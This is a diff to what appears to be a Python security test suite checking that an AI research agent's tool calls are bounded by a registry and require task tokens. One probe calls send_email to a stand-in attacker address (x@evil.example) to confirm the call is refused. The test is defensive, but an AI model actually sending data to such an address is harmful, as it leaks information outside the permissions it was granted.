@@ -80,8 +80,12 @@ check("I3: no Workload API socket in the agent's filesystem",
 
 # --- Registry ceilings, enforced outside the agent ------------------------------
 read = tool_call("read_file", {"path": "reports/q3.txt"})
-check("control: the researcher may call read_file (it reaches the tool server)",
-      read.get("result", {}).get("isError") is False and "garrison" not in json.dumps(read))
+if "no task token" in json.dumps(read):
+    # M3: every tool call needs a task token, and this probe has none.
+    check("I8 (M3): a tool call without a task token is refused", read["result"]["isError"] is True)
+else:
+    check("control: the researcher may call read_file (it reaches the tool server)",
+          read.get("result", {}).get("isError") is False and "garrison" not in json.dumps(read))
 send = tool_call("send_email", {"to": "x@evil.example", "subject": "s", "body": "b"})
 check("ceiling: the researcher may not call send_email, even directly",
       send.get("result", {}).get("isError") is True and "garrison" in json.dumps(send))
